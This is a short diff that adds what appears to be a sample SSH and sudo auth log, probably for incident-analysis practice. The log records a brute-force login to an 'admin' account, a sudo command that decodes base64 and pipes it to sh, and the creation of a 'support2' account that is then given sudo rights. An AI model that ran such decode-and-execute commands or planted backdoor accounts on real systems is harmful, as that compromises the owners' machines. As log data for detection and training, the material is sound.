@@ -1,0 +1,24 @@
+     1	Dec 16 01:02:41 srv-web01 sshd[2104]: Failed password for [conta A] from 198.51.100.23 port 40022 ssh2
+     2	Dec 16 01:02:49 srv-web01 sshd[2104]: Failed password for [conta A] from 198.51.100.23 port 40024 ssh2
+     3	Dec 16 01:02:58 srv-web01 sshd[2104]: Accepted password for [conta A] from 198.51.100.23 port 40026 ssh2
+     4	Dec 16 01:02:58 srv-web01 sshd[2104]: pam_unix(sshd:session): session opened for user [conta A](uid=1000) by (uid=0)
+     5	Dec 16 01:40:12 srv-web01 sshd[2150]: pam_unix(sshd:session): session closed for user [conta A]
+     6	Dec 16 02:14:03 srv-web01 sshd[2211]: Failed password for root from 203.0.113.45 port 51122 ssh2
+     7	Dec 16 02:14:05 srv-web01 sshd[2213]: Failed password for invalid user test from 203.0.113.45 port 51124 ssh2
+     8	Dec 16 02:14:07 srv-web01 sshd[2215]: Failed password for invalid user ubuntu from 203.0.113.45 port 51126 ssh2
+     9	Dec 16 02:14:09 srv-web01 sshd[2217]: Failed password for invalid user oracle from 203.0.113.45 port 51128 ssh2
+    10	Dec 16 02:14:11 srv-web01 sshd[2219]: Failed password for admin from 203.0.113.45 port 51130 ssh2
+    11	Dec 16 02:14:13 srv-web01 sshd[2221]: Failed password for admin from 203.0.113.45 port 51132 ssh2
+    12	Dec 16 02:14:15 srv-web01 sshd[2223]: Failed password for invalid user postgres from 203.0.113.45 port 51134 ssh2
+    13	Dec 16 02:14:17 srv-web01 sshd[2225]: Failed password for root from 203.0.113.45 port 51136 ssh2
+    14	Dec 16 02:14:19 srv-web01 sshd[2227]: Failed password for admin from 203.0.113.45 port 51138 ssh2
+    15	Dec 16 02:14:22 srv-web01 sshd[2229]: Failed password for admin from 203.0.113.45 port 51140 ssh2
+    16	Dec 16 02:14:24 srv-web01 sshd[2231]: Failed password for invalid user user from 203.0.113.45 port 51142 ssh2
+    17	Dec 16 02:14:26 srv-web01 sshd[2233]: Failed password for root from 203.0.113.45 port 51144 ssh2
+    18	Dec 16 02:14:29 srv-web01 sshd[2240]: Accepted password for admin from 203.0.113.45 port 51160 ssh2
+    19	Dec 16 02:14:29 srv-web01 sshd[2240]: pam_unix(sshd:session): session opened for user admin(uid=1001) by (uid=0)
+    20	Dec 16 02:15:02 srv-web01 sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/id
+    21	Dec 16 02:15:40 srv-web01 sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/bash -c 'echo [Base64] | base64 -d | sh'
+    22	Dec 16 02:16:10 srv-web01 useradd[2301]: new user: name=support2, UID=1002, GID=1002, home=/home/support2, shell=/bin/bash
+    23	Dec 16 02:16:21 srv-web01 sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo support2
+    24	Dec 16 02:17:05 srv-web01 sshd[2240]: pam_unix(sshd:session): session closed for user admin
